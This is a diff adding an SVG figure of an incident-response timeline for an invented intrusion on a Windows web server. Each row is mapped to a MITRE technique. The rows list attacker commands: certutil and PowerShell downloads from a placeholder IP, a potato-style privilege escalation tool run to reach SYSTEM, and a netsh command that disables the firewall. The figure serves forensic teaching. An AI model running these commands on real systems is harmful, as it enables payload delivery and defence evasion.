@@ -1,0 +1,91 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1240 532" width="1240" height="532" role="img" aria-labelledby="t d"><title id="t">Timeline of the sample case</title><desc id="d">Rows of the Timeline file for a made-up attack: step, time, source, action, details, MITRE technique with its state, and account.</desc>
+<defs><marker id="a" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto"><path d="M0 0L8 4L0 8z" fill="#566173"/></marker></defs>
+<rect width="1240" height="532" rx="10" fill="#ffffff" stroke="#c9d0da"/>
+<text x="28" y="38" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="18" font-weight="600" fill="#1c2430" text-anchor="start">Timeline.csv</text>
+<text x="150" y="38" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#566173" text-anchor="start">made-up sample case, some rows and columns</text>
+<rect x="1" y="56" width="1238" height="34" rx="0" fill="#f3f5f8" stroke="#f3f5f8"/>
+<text x="28" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">Step</text>
+<text x="78" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">Time</text>
+<text x="160" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">Source</text>
+<text x="228" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">Action</text>
+<text x="410" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">Details</text>
+<text x="880" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">MITRE</text>
+<text x="1120" y="78" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="600" fill="#566173" text-anchor="start">User</text>
+<text x="28" y="118" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">1</text>
+<text x="78" y="118" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:00:00</text>
+<text x="160" y="118" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1f5fa8" text-anchor="start">WEB</text>
+<text x="228" y="118" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">COMMAND</text>
+<text x="410" y="118" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">Runs: cmd /c certutil -urlcache -f http://198.51.100.99/a C:\Wi…</text>
+<text x="880" y="118" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1190 [Confirmed]</text>
+<text x="1120" y="118" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">-</text>
+<path d="M16 136H1224" stroke="#c9d0da"/>
+<text x="28" y="164" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">1</text>
+<text x="78" y="164" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:00:00</text>
+<text x="160" y="164" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="164" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="164" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">cmd /c certutil -urlcache -f http://198.51.100.99/a C:\Windows\…</text>
+<text x="880" y="164" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<text x="1120" y="164" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+<path d="M16 182H1224" stroke="#c9d0da"/>
+<text x="28" y="210" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">2</text>
+<text x="78" y="210" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:10:00</text>
+<text x="160" y="210" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="210" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="210" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">cmd /c C:\Windows\Temp\SamplePotato.exe -cmd "whoami"</text>
+<text x="880" y="210" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1033 [Confirmed]</text>
+<text x="1120" y="210" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+<path d="M16 228H1224" stroke="#c9d0da"/>
+<text x="28" y="256" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">2</text>
+<text x="78" y="256" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:10:00</text>
+<text x="160" y="256" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="248" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#b3261e" text-anchor="start">HOST COMMAND,</text>
+<text x="228" y="265" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#b3261e" text-anchor="start">RAISED TO SYSTEM</text>
+<text x="410" y="256" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">whoami</text>
+<text x="880" y="248" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1033 [Confirmed]</text>
+<text x="880" y="265" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1134.001 [Confirmed]</text>
+<text x="1120" y="256" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#b3261e" text-anchor="start">SYSTEM</text>
+<path d="M16 274H1224" stroke="#c9d0da"/>
+<text x="28" y="302" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">3</text>
+<text x="78" y="302" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:20:00</text>
+<text x="160" y="302" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="302" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="302" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">cmd /c netsh advfirewall set allprofiles state off</text>
+<text x="880" y="294" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#8a5a00" text-anchor="start">T1686.003 [Confirmed, probably failed]</text>
+<text x="880" y="311" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#8a5a00" text-anchor="start">T1574.001 [Hayabusa hint]</text>
+<text x="1120" y="302" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+<path d="M16 320H1224" stroke="#c9d0da"/>
+<text x="28" y="348" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">4</text>
+<text x="78" y="348" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:30:00</text>
+<text x="160" y="348" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="348" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="348" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">cmd /c powershell iwr http://198.51.100.99/b -OutFile C:\denied…</text>
+<text x="880" y="340" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.001 [Confirmed]</text>
+<text x="880" y="357" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<text x="1120" y="348" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+<path d="M16 366H1224" stroke="#c9d0da"/>
+<text x="28" y="394" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">4</text>
+<text x="78" y="394" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:30:00</text>
+<text x="160" y="394" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="394" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="394" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">powershell iwr http://198.51.100.99/b -OutFile C:\denied.exe</text>
+<text x="880" y="386" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.001 [Confirmed]</text>
+<text x="880" y="403" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<text x="1120" y="394" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+<path d="M16 412H1224" stroke="#c9d0da"/>
+<text x="28" y="440" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">5</text>
+<text x="78" y="440" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:40:00</text>
+<text x="160" y="440" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="440" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="440" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">cmd /c powershell iwr http://198.51.100.99/c -OutFile $out</text>
+<text x="880" y="432" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.001 [Confirmed]</text>
+<text x="880" y="449" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1105 [Confirmed]</text>
+<text x="1120" y="440" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+<path d="M16 458H1224" stroke="#c9d0da"/>
+<text x="28" y="486" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="14" font-weight="400" fill="#1c2430" text-anchor="start">6</text>
+<text x="78" y="486" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">10:50:00</text>
+<text x="160" y="486" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST</text>
+<text x="228" y="486" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="600" fill="#1c2430" text-anchor="start">HOST COMMAND</text>
+<text x="410" y="486" font-family="Consolas,Menlo,'DejaVu Sans Mono',monospace" font-size="12.5" font-weight="400" fill="#1c2430" text-anchor="start">cmd /c C:\odd\tool.exe 1</text>
+<text x="880" y="486" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="12.5" font-weight="600" fill="#1d6b45" text-anchor="start">T1059.003 [Confirmed]</text>
+<text x="1120" y="486" font-family="'Segoe UI',-apple-system,Helvetica,Arial,sans-serif" font-size="13" font-weight="400" fill="#1c2430" text-anchor="start">DefaultAppPool</text>
+</svg>
